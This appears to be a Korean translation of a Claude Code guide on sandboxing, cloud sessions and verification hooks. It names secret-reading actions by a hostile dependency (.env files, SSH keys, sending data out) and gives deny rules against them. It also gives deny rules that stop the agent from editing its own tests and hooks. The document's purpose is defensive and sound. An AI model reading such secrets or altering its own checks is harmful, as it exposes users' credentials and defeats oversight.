+<p>샌드박스가 없으면 <code>.env</code> 거부 규칙은 명령이 실행되기 전에 Claude Code가 확인하는 것이 전부입니다. 이 시점에 Claude Code가 보는 것은 <code>npm test</code>뿐이므로, 그 스크립트가 결국 어떤 파일을 열지는 알 수 없습니다. 반면 샌드박스를 켜면 같은 규칙이 운영체제 수준에서도 적용됩니다. 따라서 해당 의존성이 env 파일을 열려고 하면 그냥 차단됩니다.</p>
+<table><thead><tr><th>의존성이 시도하는 동작</th><th>샌드박스 없음</th><th>샌드박스 있음</th></tr></thead><tbody><tr><td><code>.env</code> 열기</td><td>동작함</td><td>거부 규칙에 의해 차단됨</td></tr><tr><td>프로젝트 외부에 쓰기</td><td>동작함</td><td>임시 폴더를 제외하고 기본적으로 차단됨</td></tr><tr><td>서버로 데이터 전송</td><td>동작함</td><td>허용된 호스트가 아니면 차단됨</td></tr><tr><td>SSH 키 읽기</td><td>동작함</td><td>기본적으로 차단됨</td></tr><tr><td>셸에서 export한 토큰 읽기</td><td>동작함</td><td>해당 토큰에 대한 규칙을 추가하기 전까지는 여전히 동작함</td></tr></tbody></table>
+<p><strong>유의 사항:</strong> 샌드박스는 실수를 잡아내는 데는 효과적이지만 <a href="https://code.claude.com/docs/en/sandboxing">보안 경계(security boundary)가 아니므로</a>, 악성 코드는 여전히 우회할 방법을 찾을 수 있습니다. 기본적으로 샌드박스 안의 명령도 여러분의 머신 대부분을 읽을 수 있습니다. 그리고 자동 모드(auto mode)에서는 여러분 또는 분류기(classifier)가 허용한 모든 호스트에 접근할 수 있습니다. 일부 데스크톱 세션(및 구버전)은 아직 SSH 키를 차단하지 않으므로, 앞에서 설정한 <code>Read(~/.ssh/**)</code> 규칙은 그대로 유지하십시오.</p>
+<p>아래 박스의 첫 번째 단계를 마친 후, <code>~/.claude/settings.json</code>에 다음과 같이 설정할 수 있습니다.</p>
+CODEJSON
+<pre><code>{
+  "sandbox": {
+    "enabled": true,
+    "autoAllowBashIfSandboxed": false,
+    "allowUnsandboxedCommands": false,
+    "failIfUnavailable": true,
+    "credentials": {
+      "envVars": [{ "name": "YOUR_TOKEN_NAME", "mode": "deny" }]
+    }
+  }
+}</code></pre>
+<ul>
+<li><code>autoAllowBashIfSandboxed</code>를 끄면, 명령은 여전히 여러분의 규칙과 분류기를 거칩니다.</li>
+<li><code>allowUnsandboxedCommands</code>를 끄면 엄격 모드가 되므로, Claude가 해당 명령을 샌드박스 밖에서 다시 시도할 수 없습니다.</li>
+<li><code>failIfUnavailable</code>를 켜면, 샌드박스가 시작되지 못할 때 Claude Code도 시작되지 않습니다.</li>
+<li>그리고 <code>credentials.envVars</code>에 나열한 항목은 샌드박스 안에서 명령이 실행되기 전에 제거됩니다.</li>
+</ul>
+<p>저장소에 자체 <code>.claude/settings.json</code>이 있을 수 있으며, 그 파일이 이러한 설정을 완화하거나 샌드박스를 아예 끌 수도 있다는 점에 유의하십시오. 따라서 저장소를 클론했다면 그 안에서 Claude를 시작하기 전에 해당 파일을 먼저 확인하십시오.</p>
+<p><strong>직접 해보기:</strong> <code>claude --settings '{"sandbox": {"enabled": true, "allowUnsandboxedCommands": false}}'</code> 명령으로 한 세션에 한해 시험해 볼 수 있습니다. 제대로 동작하는지 확인하려면 Claude에게 <code>touch ../hello.txt</code>를 실행하도록 요청하십시오. 이 명령은 프로젝트보다 한 단계 위 폴더에 빈 파일을 추가할 뿐이므로, <a href="https://code.claude.com/docs/en/sandbox-setup#confirm-commands-run-inside-the-sandbox">실패해야 정상입니다</a>.</p>
+<p><strong>변경할 내용</strong></p>
+<ol>
+<li>샌드박스에서는 SSH 키가 기본적으로 차단되므로 SSH를 통한 Git이 동작하지 않습니다. HTTPS는 보통 그대로 동작하지만, 이 경우 테스트도 같은 로그인을 사용할 수 있으므로, 직접 push하거나 해당 저장소 전용 토큰을 사용하는 편이 좋습니다.</li>
+<li>이제 설정을 추가할 수 있습니다. 셸에 있는 모든 토큰에 대한 항목과, 토큰을 export하는 파일에 대한 Read 규칙을 넣으십시오. Linux나 WSL2를 사용한다면 먼저 <a href="https://code.claude.com/docs/en/sandbox-setup#set-up-linux-and-wsl2"><code>bubblewrap</code>과 <code>socat</code>을 설치</a>해야 합니다. 네이티브 Windows에는 샌드박스가 없으므로 이 단계는 건너뛰어도 됩니다.</li>
+<li>그런 다음 새 세션에서 Claude에게 테스트와 빌드를 실행하게 하여, 무엇이 깨지는지 바로 확인하십시오. 시크릿을 더 이상 읽을 수 없어서 실패한 경우에는, Claude에게 가짜 값을 설정해 달라고 요청하십시오.</li>
+</ol>
+<p><strong>알아두면 좋은 점</strong></p>
+<ul>
+<li>항상 필요한 호스트가 있다면 <code>sandbox.network.allowedDomains</code>에 추가할 수 있습니다. 분류기가 다른 호스트를 허용하지 않도록 하려면, 본인의 파일에서 <code>sandbox.network.strictAllowlist</code>를 <code>true</code>로 설정할 수도 있습니다.</li>
+<li>일부 도구는 샌드박스 안에서 실행할 수 없으므로, 이런 도구는 <code>sandbox.excludedCommands</code>에 추가할 수 있습니다. 다만 이 목록에 있는 명령은 샌드박스 없이 실행되므로, 테스트 러너나 <code>"docker *"</code>처럼 범위가 넓은 항목은 절대 넣지 마십시오.</li>
+<li>데이터베이스는 샌드박스 안에서 다루기 까다로우므로, 해당 테스트는 클라우드에서 실행하는 편이 더 쉽습니다. <a href="https://code.claude.com/docs/en/sandbox-troubleshooting">문서</a>에서 Docker, <code>gh</code>, localhost를 다룹니다.</li>
+</ul>
+<h2>클라우드에서 긴 세션 실행</h2>
+<p>샌드박스는 Claude가 실행하는 셸 명령과 그 명령이 시작하는 프로세스만 보호합니다. Claude 자체의 파일 도구, MCP 서버, 훅(hook)은 모두 샌드박스 밖에서 실행되므로, 세션의 나머지 부분은 여전히 여러분의 머신에서 그 안에 있는 모든 것과 함께 실행됩니다.</p>
+<p>가장 이상적인 방법은 이러한 문제가 아예 존재하지 않는 환경에서 전체 작업을 실행하는 것입니다. 바로 <a href="https://code.claude.com/docs/en/claude-code-on-the-web">클라우드 세션(cloud session)</a>입니다. 클라우드 세션을 사용하면 저장소(repo)의 새 복사본이 있는 별도의 머신에서 Claude를 실행할 수 있습니다. 노트북을 닫아도 계속 실행되므로, 몇 시간씩 걸리는 세션에는 꼭 필요한 기능입니다.</p>
+<figure><video src="../../assets/images/4a4381b0b2eedd3bede53bb6537b808679ea112809df6cac7beeb9a486426050.mp4" poster="../../assets/images/d3b0eb479e05074d8acc81025e26d9e5bcbbd058d1de75afcdf54d25e5002cbf.png" controls="" muted="" loop="" playsinline="" preload="none" aria-label="Your machine: in the sandbox are Bash commands and their child processes, not in the sandbox are Read, Edit, WebFetch, MCP servers and hooks. Then a cloud session, a box with a run and a fresh copy of your repo in it. Your .env, SSH keys and GitHub token are not on it, and it reaches its goal while your laptop is closed."></video></figure>
+<p>env 파일은 git에 포함되어 있지 않으므로(커밋한 적이 없다면 말입니다!) 이 문제는 자동으로 해결되고, SSH 키도 마찬가지입니다.</p>
+<p>Claude는 여전히 코드를 푸시할 수 있지만, 기본적으로 GitHub 토큰도 그 머신에는 없습니다. 토큰은 요청이 머신을 벗어난 뒤에야 추가됩니다.</p>
+<p>(Claude API용 키가 아닌) 다른 API 키가 필요하다면 네트워크 시크릿(network secret)으로 추가할 수 있으며, 이렇게 하면 Claude는 키를 보지 않고도 사용할 수 있습니다. 또한 기본적으로 네트워크 접근은 패키지 레지스트리와 GitHub 같은 대상으로 제한되므로, Claude가 다른 호스트에 접근하게 하려면 환경에 도메인을 명시적으로 추가해야 합니다.</p>
+<p><strong>더 알아보기:</strong> <a href="https://code.claude.com/docs/en/claude-code-on-the-web#security-and-isolation">클라우드 세션이 격리되는 방식</a>에 대해 더 자세히 읽어볼 수 있습니다. 컨테이너나 직접 운영하는 VM을 사용하고 싶다면 <a href="https://code.claude.com/docs/en/sandbox-environments">선택지를 비교</a>해 볼 수도 있습니다.</p>
+<h3>환경 설정</h3>
+<p>그 머신에 무엇이 있고 무엇에 접근할 수 있는지는 <a href="https://code.claude.com/docs/en/cloud-environments">클라우드 환경(cloud environment)</a>에 따라 결정됩니다. 기본 환경으로 시작하지만, 프로젝트마다 하나씩 만드는 것이 좋습니다. 보통은 Claude에게 설정을 요청하면 됩니다(이 섹션 끝에 사용할 프롬프트가 있습니다). 다만 승인하는 사람은 사용자이므로, 중요한 네 가지 설정을 알아 두면 좋습니다.</p>
+<table><thead><tr><th>설정</th><th>입력할 내용</th></tr></thead><tbody><tr><td>네트워크 접근</td><td>접근할 수 있는 호스트입니다: <strong>None</strong>, <strong>Limited</strong>, <strong>Full</strong> 중에서 선택합니다. 기본값은 Limited입니다. <strong>Allow package managers</strong>가 체크되어 있으면 패키지 레지스트리, GitHub, AWS 등을 포함한 기본 제공 목록이 허용되며, <strong>Allowed domains</strong>에 추가한 도메인도 함께 허용됩니다</td></tr><tr><td>설정 스크립트(Setup script)</td><td>머신에 아직 설치되어 있지 않은 도구를 설치합니다. Claude가 시작되기 전에 실행되며, 결과는 캐시됩니다</td></tr><tr><td>환경 변수(Environment variables)</td><td>설정값과 테스트 값을 넣습니다. Claude가 이 값을 읽을 수 있으므로 실제 시크릿은 넣지 마십시오</td></tr><tr><td>네트워크 시크릿(Network secrets)</td><td>API 키를 넣습니다. 키는 요청이 머신을 벗어난 뒤에 추가되므로, Claude는 키를 보지 않고도 사용할 수 있습니다</td></tr></tbody></table>
+<p><strong>참고:</strong> Claude가 환경을 대신 설정해 줄 수 있습니다. 직접 설정하고 싶다면 <a href="https://claude.ai/code">claude.ai/code</a>에서 메시지 입력창 아래의 첫 번째 버튼을 클릭하고 <strong>New environment</strong>를 선택하십시오.</p>
+<p>이 머신은 (직접 호스팅하지 않는 한) 항상 Ubuntu에서 실행되며, 주요 언어, Docker, Postgres, Redis, Chrome이 이미 설치되어 있어 추가로 필요한 것이 많지 않은 경우가 대부분입니다. 다만 데이터베이스와 스테이징 API가 있는 앱이라면 환경은 다음과 같을 수 있습니다.</p>
+CODEText
+<pre><code># Network access: Limited, with Allow package managers checked
+# Allowed domains
+*.staging.example.com
+
+# Setup script
+apt-get update &amp;&amp; apt-get install -y ffmpeg
+service postgresql start
+su postgres -c "psql -c \"CREATE USER test WITH PASSWORD 'test'\""
+su postgres -c "createdb -O test app"
+
+# Environment variables
+DATABASE_URL=postgres://test:test@localhost:5432/app
+API_URL=https://api.staging.example.com
+
+# Network secret
+Secret type       Bearer
+Allowed websites  api.staging.example.com
+Value             your staging key</code></pre>
+<h3>세션 시작</h3>
+<p>브라우저에서는 메시지 입력창 아래에서 환경, 저장소, 브랜치를 선택하고 모드를 <strong>Auto</strong>로 설정한 뒤 프롬프트를 보냅니다. 터미널에서는 <code>/remote-env</code>를 한 번 실행해 환경을 선택하면, 이후에는 명령어 하나로 시작할 수 있습니다.</p>
+CODEShell
+<pre><code>claude --cloud "Fix the failing test in src/auth/auth.test.ts"</code></pre>
+<p>이 명령은 현재 작업 중인 브랜치를 GitHub에서 클론하므로 먼저 푸시해야 합니다. 해당 브랜치가 GitHub에 없으면 세션은 시작되지만 사용자의 브랜치에서 시작되지 않으므로, 훅(hook)과 규칙이 누락될 수 있습니다.</p>
+<p>모드가 Auto로 되어 있는지 확인한 다음에는 노트북을 닫아도 됩니다! claude.ai/code나 모바일 앱에서 진행 상황을 확인할 수 있습니다. 작업이 끝나면 그곳에서 diff를 열어 코멘트를 남기고 <strong>Create PR</strong>을 클릭합니다.</p>
+<p><strong>직접 해 보기:</strong> 노트북에 있던 것 중 빠진 것이 있다면 <a href="https://code.claude.com/docs/en/cloud-environments#what-carries-over-from-your-setup">실제로 옮겨지는 항목</a>을 확인하십시오. Claude에게 <code>check-tools</code> 실행을 요청해 설치된 도구를 확인할 수도 있습니다.</p>
+<h3>머신 밖으로 나가는 것 제한</h3>
+<p>클라우드 세션을 사용하면 노트북을 닫은 상태에서도 오래 걸리는 세션을 실행할 수 있습니다. 머신은 일회용이지만, 푸시한 커밋이나 커넥터(connector)를 통해 보낸 메시지처럼 머신 밖으로 나간 것은 일회용이 아닙니다.</p>
+<p>Auto 모드는 강제 푸시(force push)나 커밋에 포함된 시크릿 같은 것을 여전히 차단하며, 거부 규칙(deny rules)도 저장소와 함께 전달됩니다. 그래도 추가로 제한해야 할 것이 세 가지 있습니다.</p>
+<ul>
+<li>Claude는 키가 허용하는 모든 작업에 그 키를 사용할 수 있으므로, 키의 권한 범위를 가능한 한 최소로 설정하십시오.</li>
+<li>GitHub 입장에서는 여전히 사용자가 푸시하는 것이므로, 실제 작업을 시작하기 전에 <a href="https://claude.dev/blog/rethinking-claude-code-best-practices/#run-the-same-ci-on-every-pr">기본 브랜치를 보호</a>하십시오.</li>
+<li><a href="https://code.claude.com/docs/en/cloud-environments#default-allowed-domains">기본 목록</a>에 있는 일부 호스트에는 누구나 업로드할 수 있으므로, 비공개 코드라면 <strong>Allow package managers</strong> 체크를 해제하고 필요한 도메인(사용하는 패키지 레지스트리 포함)만 나열하십시오.</li>
+</ul>
+<p><strong>참고:</strong> <code>~/.claude/settings.json</code>은 노트북에 남아 있으므로, 클라우드 세션은 Auto 모드에서 신뢰하도록 설정해 둔 내용을 알지 못합니다. Claude가 저장소 밖의 무언가를 필요로 한다면 "이것을 acme/deploy에 푸시해 줘"처럼 프롬프트에서 직접 알려 주십시오.</p>
+<p><strong>변경할 사항</strong></p>
+<ol>
+<li><a href="https://claude.ai/code">claude.ai/code</a>에 접속해 GitHub를 연결하고, 저장소에 Claude GitHub App을 설치합니다.</li>
+<li>실제 작업을 맡기기 전에, 환경만 설정하는 세션을 먼저 시작합니다. Claude가 승인할 항목을 보여 주며, 키는 Claude가 보지 못하도록 양식(form)에 입력합니다.</li>
+</ol>
+PROMPT
+<pre><code>Set up a cloud environment for this repo. Install the dependencies and run the tests as they are, without changing, mocking or skipping anything, because a failure tells us what's missing.
+Then add what's needed: only the hosts we really use, commands for the setup script, environment variables with test values, and a network secret for every API that needs a real key. Include anything you had to install or start yourself. If you can't change the environment from here, give me the list instead.</code></pre>
+<ol start="3">
+<li>승인하는 내용, 특히 호스트를 꼼꼼히 읽어 보십시오. Claude가 직접 설정하는 대신 목록을 알려 준다면, 환경을 만들고 직접 추가하십시오.</li>
+<li>노트북에서와 같은 결과가 나올 때까지 새 세션에서 테스트를 다시 실행합니다. 그리고 필요하지 않은 커넥터는 끄십시오.</li>
+</ol>
+<p><strong>알아두면 좋은 점</strong></p>
+<ul>
+<li>이 기능을 사용하려면 Pro, Max, Ultra, Team 또는 Enterprise 플랜이 필요합니다(Enterprise에서는 시트에 따라 다릅니다). API 키, 클라우드 제공자, Zero Data Retention, 고객 관리형 암호화 키와는 함께 사용할 수 없으며, HIPAA를 적용하는 경우 조직에서 먼저 설정해야 합니다. <a href="https://code.claude.com/docs/en/self-hosted-environments">셀프 호스팅 환경</a>(베타)은 동작 방식이 조금 다릅니다.</li>
+<li>GitHub, 커넥터(사용자 본인의 환경), Anthropic API(Claude Code 자체 요청용), 그리고 <a href="https://code.claude.com/docs/en/cloud-environments#add-network-secrets">네트워크 시크릿</a>에 등록된 호스트에는 None으로 설정해도 항상 접근할 수 있습니다.</li>
+<li>설정 스크립트가 실패하더라도 웹, 데스크톱, 모바일 앱의 세션은 설치에 실패한 항목만 빠진 채로 시작되므로, 처음에는 출력을 확인하는 것이 좋습니다. CLI나 Slack에서는 세션 시작 자체가 실패할 수 있습니다. 또한 설정 스크립트는 약 5분 미만으로 끝나는 경우에만 캐시됩니다.</li>
+<li>모든 플랜에서 본인의 환경에는 시크릿을 추가할 수 있습니다. Team과 Enterprise에서 Owner가 아닌 경우에는 더 간단한 형식(호스트 하나, 와일드카드 불가)을 사용합니다. 공유 환경에는 Owner만 시크릿을 추가할 수 있습니다.</li>
+<li>세션이 시작될 때는 Postgres 같은 서비스가 아직 실행되고 있지 않으므로, 해당 서비스는 나중에 <code>scripts/check.sh</code>에서 시작합니다.</li>
+<li>저장소에 GitHub App이 없으면 <code>claude --cloud</code>는 대신 로컬 저장소를 업로드하며, 추적 중인 파일의 커밋되지 않은 변경 사항도 포함됩니다.</li>
+<li>deny 규칙과 훅(hook)은 세션에 저장소가 하나일 때만 함께 전달됩니다. 또한 내장 GitHub 도구에는 적용되지 않으므로, 머지를 실제로 막는 것은 브랜치 규칙입니다.</li>
+</ul>
+<h2>Claude가 통과해야 하는 검증 추가</h2>
+<p><strong>4부 중 3부: 검증</strong></p>
+<p>안전성 외에도 Claude가 올바른 작업을 하고 있는지 확인해야 합니다. 작업 과정에 직접 참여할 때는 모든 변경을 직접 보았기 때문에 결과물이 좋다는 것을 알 수 있었습니다. 하지만 Claude가 백그라운드에서 몇 시간씩 작업하면 그럴 수 없고, 마지막에 모든 파일을 다 읽어 볼 수도 없습니다.</p>
+<p>예를 들어 인증을 새로운 API로 옮기라고 요청했다고 가정해 봅시다. Claude는 우리가 원하는 바를 매우 잘 이해하지만, 작업 도중에 내려야 하는 작은 결정이 여전히 많습니다. 그래서 완전히 같은 프롬프트로도 어떤 실행에서는 새 API로 옮기되 기존 API를 그대로 남겨 둘 수 있습니다. 다른 실행에서는 새 로그인에 대해서만 옮길 수 있고, 또 다른 실행에서는 옮기기는 하지만 모든 사용자를 로그아웃시킬 수도 있습니다.</p>
+<figure><video src="../../assets/images/80be01e9ffcaaf3ef7562c7c33ba15868892d392c480a3f4811e8439a6e88c49.mp4" poster="../../assets/images/5e3ffd5d6beb9237ac183928a100029a8568fc8ea6b9f3d3418e9c46d25fc1bc.png" controls="" muted="" loop="" playsinline="" preload="none" aria-label="The prompt Move auth over to the new API ends in different places: it leaves the old API in, only moves new logins, or logs everyone out. With three checks along the way, the acceptance tests, the full suite and the typecheck, the run fails the first one, finds another way, and then passes each one up to the goal."></video></figure>
+<p>이 결과들은 모두 그럴듯해 보이므로, 테스트, 빌드, 스크린샷처럼 통과 또는 실패로 판정되는 검증을 중간에 추가하면 큰 도움이 됩니다. 모든 사용자를 로그아웃시키는 실행은 첫 번째 검증에서 실패하므로 다른 방법을 찾아야 합니다.</p>
+<h3>테스트 먼저 작성</h3>
+<p>Claude가 코드를 변경하기 전에, "완료"의 의미를 인수 테스트(acceptance test)로 작성하게 할 수 있습니다. 인수 테스트는 사용자 관점에서 결과를 확인하는 테스트입니다(예: 이전 후에도 사용자가 로그인 상태를 유지하는지). 이 테스트는 반드시 검토해야 하지만, 마지막에 전체 변경 사항을 검토하는 것보다는 훨씬 적은 분량입니다.</p>
+<p>어떤 종류의 테스트를 고르느냐도 중요합니다. 단위 테스트는 모두 통과하는데도 기능은 고장 나 있을 수 있기 때문입니다. Addy가 최근에 <a href="https://claude.dev/blog/how-the-claude-code-team-thinks-about-verification/">속이기 더 어려운 테스트</a>에 대해 글을 썼습니다.</p>
+<table><thead><tr><th>테스트</th><th>동작</th></tr></thead><tbody><tr><td>엔드투엔드(End-to-end)</td><td>실제 흐름을 처음부터 끝까지 수행합니다</td></tr><tr><td>속성 기반(Property)</td><td>항상 참이어야 하는 조건을 깨뜨리기 위해 다양한 입력을 대량으로 생성합니다</td></tr><tr><td>차등(Differential)</td><td>같은 입력을 기존 코드와 새 코드에 보내 결과를 비교하며, 이번 같은 마이그레이션에 아주 적합합니다</td></tr></tbody></table>
+<h3>Claude의 앱 직접 실행</h3>
+<p>테스트 외에도 Claude가 앱을 직접 시작하고 사용자처럼 화면을 클릭해 보게 하는 것이 좋습니다. 이 단계를 <code>verify</code>라는 스킬(skill)에 적어 두면, Claude Code가 커밋하기 전에 해당 단계를 따르도록 Claude에게 상기시켜 줍니다.</p>
+<p><strong>직접 해 보기:</strong> 다음 변경 후에 <code>/verify</code>를 실행해 보십시오. <a href="https://code.claude.com/docs/en/skills#run-and-verify-your-app">별도 설정 없이 동작합니다</a>.</p>
+<p><strong>변경할 내용</strong></p>
+<ol>
+<li>먼저 테스트부터 시작합니다. 바로 검토해야 하므로 본인의 컴퓨터에서 진행하십시오. 사용자가 로그아웃되는 경우처럼 무엇이 잘못될 수 있는지 더 많이 알려 줄수록 결과가 좋아집니다.</li>
+</ol>
+PROMPT
+<pre><code>We're going to [the change, and why]. Before we change any code, write the tests that tell us when it's done, and put them in [folder].
+Focus on what could look fine and still be wrong, like [what you're worried about]. Test real flows from the outside, so any good solution passes. Where the behavior has to stay the same, run generated inputs through today's code and save the results to compare against later.
+I'm going to read every test, so keep the set small. Show me which ones fail today and why, and then stop so I can review them.</code></pre>
+<ol start="2">
+<li>테스트가 마음에 들면 커밋합니다. 그런 다음 <code>deny</code> 목록에 <code>Edit(/tests/acceptance/**)</code> 같은 Edit 규칙을 추가해, Claude가 테스트를 통과시키려고 테스트 자체를 수정하지 못하게 합니다.</li>
+<li>저장소마다 한 번씩 Claude가 <code>verify</code> 스킬을 작성하게 합니다(내장 <code>/verify</code>도 아직 스킬이 없으면 하나를 만들어 줍니다).</li>
+</ol>
+PROMPT
+<pre><code>Write a skill at .claude/skills/verify/SKILL.md that explains how to check a change by really running this project, the way someone would use it. Include the exact commands to install it, start it and get test data in. It has to work in a cloud session, so from a fresh clone, without a screen and with test data only.
+For every change, it should go through the part that changed, try something that should fail, and show the output or a screenshot.
+Follow it yourself in a fresh clone and fix the steps that don't work. If something in the project is slow or flaky, tell me about it.</code></pre>
+<p><strong>알아 두면 좋은 점</strong></p>
+<ul>
+<li>샌드박스 설정은 클라우드 세션으로 전달되지 않으므로, 클라우드에서는 스크립트가 해당 테스트를 여전히 변경할 수 있습니다. 따라서 머지하기 직전에 해당 폴더를 커밋과 비교하는 <code>git diff</code>를 실행하고, 그 뒤에 규칙을 제거하십시오.</li>
+<li><code>verify</code>는 여전히 지시문이므로 Claude가 건너뛸 수 있습니다.</li>
+</ul>
+<h2>훅에서 검증 실행</h2>
+<p>이제 테스트와 앱을 시험해 볼 방법이 생겼지만, Claude가 완료했다고 말하기 전에 실제로 실행해야만 도움이 됩니다. 이를 요청하는 가장 쉬운 방법은 프롬프트에 쓰는 것입니다. 완료가 어떤 상태인지 알려 주고, 우리가 현장에 없었으니 실제 출력을 보여 달라고 요청합니다. <a href="https://code.claude.com/docs/en/goal"><code>/goal</code></a>을 설정할 수도 있으며, 이 경우 매 턴이 끝날 때마다 모델이 Claude가 목표에 도달했는지 확인합니다.</p>
+<p>하지만 프롬프트는 모델이 그대로 수행한다는 보장이 아니며, 긴 세션에서는 컴팩션(compaction) 이후에 지시 사항이 사라질 수도 있습니다. 따라서 <em>반드시</em> 실행되어야 하는 검증에는 <a href="https://code.claude.com/docs/en/hooks">훅</a>을 사용하는 것이 좋습니다. 훅은 Claude Code가 특정 시점에 실행하는 스크립트입니다. 언제 실행하고 무엇을 검사할지를 직접 정할 수 있으므로 훅을 쓰면 제어할 수 있는 범위가 넓어집니다. 예를 들어 Claude가 파일을 수정할 때마다 린터를 실행하는 훅이나, 작업을 멈추려 할 때 테스트를 실행하는 훅을 설정할 수 있습니다.</p>
+<p>테스트가 실패하면 Claude는 아직 고쳐지지 않은 부분을 확인하고 다시 돌아가 수정합니다.</p>
+<p><strong>더 알아보기:</strong> 공식 문서에서 <a href="https://code.claude.com/docs/en/goal#compare-ways-to-keep-a-session-running"><code>/goal</code>과 Stop 훅을 비교</a>하고, <a href="https://code.claude.com/docs/en/goal#write-an-effective-condition">좋은 조건을 작성하는 방법</a>을 설명합니다.</p>
+<p>이 설정은 저장소의 <code>.claude/settings.json</code>에 넣으며, Claude가 작업을 멈추려 할 때마다 스크립트를 실행합니다.</p>
+CODEJSON
+<pre><code>{
+  "hooks": {
+    "Stop": [{
+      "hooks": [{
+        "type": "command",
+        "command": "bash",
+        "args": ["${CLAUDE_PROJECT_DIR}/.claude/hooks/on-stop.sh"]
+      }]
+    }]
+  }
+}</code></pre>
+<p>이 스크립트의 종료 코드(exit code)에 따라 다음 동작이 결정됩니다.</p>
+<table><thead><tr><th>종료 코드</th><th>동작</th></tr></thead><tbody><tr><td>0</td><td>검사를 통과했으므로 Claude가 작업을 멈출 수 있습니다</td></tr><tr><td>2</td><td>검사에 실패했습니다. Claude는 아직 멈출 수 없으며, stderr에 출력된 내용을 읽고 다시 시도합니다</td></tr><tr><td>1 또는 그 외의 값</td><td>Claude Code는 검사가 아니라 훅 자체가 고장 났다고 판단합니다. 오류 알림이 표시되고, Claude는 다시 시도하지 않고 그대로 작업을 마칩니다</td></tr></tbody></table>
+<p>테스트가 실패하면 종료 코드 1로 끝나는 경우가 흔하지만, Claude Code는 이를 훅 고장으로 처리하기 때문에 Claude는 그대로 작업을 마치게 됩니다. 따라서 이 값을 직접 exit 2로 바꿔 주어야 하며, Claude가 무엇이 실패했는지 볼 수 있도록 출력은 stderr로 보내야 합니다.</p>
+CODEShell
+<pre><code>#!/bin/bash
+# .claude/hooks/on-stop.sh
+cd "$CLAUDE_PROJECT_DIR" || exit 2
+
+# If the tests fail, show Claude why and send it back
+npm test &gt;&amp;2 || { echo "Tests failed"; exit 2; }</code></pre>
+<figure><video src="../../assets/images/dd6d48299008fe44471f5d024dffde519a07a4484d0f58365719b2f2b7165ead.mp4" poster="../../assets/images/9db54e15e4f4bb87335f06c83ca274832d2a651d28ed40ab0f72a1728b1ae718.png" controls="" muted="" loop="" playsinline="" preload="none" aria-label="Your tests fail in a Stop hook. With exit 1, Claude just carries on and finishes while they are still failing. With exit 2, Claude gets the output and keeps working, and it only finishes once the tests pass."></video></figure>
+<p>긴 세션에서는 테스트 외에 더 많은 항목을 검사하는 것이 좋습니다. 아래 스크립트는 그대로 복사해서 사용할 수 있으며, <code>scripts/check.sh</code>에 직접 사용하는 테스트, 빌드, 린트 명령을 넣으면 됩니다.</p>
+CODEShell
+<pre><code>#!/bin/bash
+# .claude/hooks/on-stop.sh
+
+# Only do this in a cloud session
+[ "$CLAUDE_CODE_REMOTE" = "true" ] || exit 0
+cd "$CLAUDE_PROJECT_DIR" || exit 2
+
+# Your checks pass, so Claude can stop
+bash scripts/check.sh &gt;&amp;2 &amp;&amp; exit 0
+
+# They don't, so send Claude back
+echo "Checks failed"
+exit 2</code></pre>
+<p>훅은 샌드박스 밖에서 실행되기 때문에, 이 스크립트는 클라우드 세션에서만 검사를 실행합니다. 로컬 환경에서는 테스트가 다시 모든 자원에 접근할 수 있게 됩니다.</p>
+<p>절대 통과할 수 없는 검사 때문에 세션이 아주 오랫동안 계속되는 일을 막으려면, Claude에게 스크립트가 세 번 시도한 뒤 포기하도록 만들어 달라고 요청할 수 있습니다(<a href="https://claude.dev/blog/how-the-claude-code-team-thinks-about-verification/">저희 팀도 같은 방식을 사용합니다</a>). 이 경우 실패하는 코드가 이 훅을 통과할 수도 있으므로, 머지하기 전에 검사를 한 번 더 실행하는 것이 좋습니다.</p>
+<p><strong>직접 해보기:</strong> <code>/hooks</code>를 실행해 Claude Code가 훅을 인식했는지 확인합니다. 기대한 대로 동작하지 않으면 <code>claude --debug</code>로 시작해서 <a href="https://code.claude.com/docs/en/hooks#debug-hooks">로그를 확인</a>하십시오. <a href="https://code.claude.com/docs/en/hooks-guide">더 많은 예시</a>도 참고할 수 있습니다.</p>
+<p><strong>변경할 부분</strong></p>
+<ol>
+<li>Claude에게 <code>scripts/check.sh</code>를 작성하게 합니다. 이 스크립트는 Claude가 턴을 끝낼 때마다 실행되므로 빠르게 유지해야 합니다.</li>
+</ol>
+PROMPT
+<pre><code>Write scripts/check.sh with the checks that have to pass before a PR, including the tests in [folder]. Look at our CI and README for the commands.
+It runs on Ubuntu, in cloud sessions and in CI, from a fresh clone. So install dependencies and start services, but only when that's needed. Run every check, end with a short list of what failed, and exit with an error if anything did.
+It runs often, so leave out what takes more than [two minutes] and tell me what you left for CI.</code></pre>
+<ol start="2">
+<li>훅과 <code>on-stop.sh</code>를 저장소에 복사하고, <code>deny</code> 목록에 <code>Edit(/.claude/hooks/**)</code>, <code>Edit(/.claude/settings*.json)</code>, <code>Edit(/scripts/check.sh)</code>를 추가합니다.</li>
+<li><code>prompt.txt</code>에 완료 상태가 어떤 모습인지 포함하여 프롬프트를 작성합니다.</li>
+</ol>
+PROMPT
+<pre><code>[What needs to happen, why, and what's out of scope.]
+You're done when scripts/check.sh passes, including the tests in [folder]. Those tests check the work, so solve the real problem and not just the cases they cover.
+I won't be around, so make the small decisions yourself and commit as you go. If you can't reach something you need or a test looks wrong, push what you have and tell me what's blocking you.
+Open a PR with how you tested it and the output, the decisions you made, the risk, and how to revert it. Leave the merge to me.</code></pre>
+<ol start="4">
+<li>이제 모든 내용을 커밋하고 새 브랜치에 푸시한 다음 <code>claude --cloud "$(cat prompt.txt)"</code>를 실행합니다. 처음에는 일부러 테스트를 하나 깨뜨려 보면 훅이 Claude를 다시 작업으로 돌려보내는 모습을 확인할 수 있습니다.</li>
+</ol>
+<p><strong>알아둘 점</strong></p>
+<ul>
+<li>마지막 <code>echo</code>는 반드시 유지하십시오. stdout이 비어 있고 stderr에 "no such file"이 출력되면(테스트에서도 이 메시지가 출력될 수 있습니다), Claude Code는 스크립트 자체가 없다고 판단합니다.</li>
+<li>훅은 10분이 지나면 취소되고, 그러면 Claude는 그대로 멈출 수 있습니다. 검사에 더 오래 걸린다면 <code>args</code> 옆에 초 단위의 <code>timeout</code>을 추가하거나, 느린 검사는 CI로 옮기십시오.</li>
+</ul>
+<h2>모든 PR에서 동일한 CI 실행</h2>
+<p>이제 모든 단계마다 저희가 개입하지 않아도 되는 세션이 하나 생겼으므로, 자연스럽게 이런 세션을 여러 개 더 시작할 수 있습니다. 각 세션은 자신만의 머신을 사용하므로 모두 같은 폴더에서 작업하지 않습니다.</p>
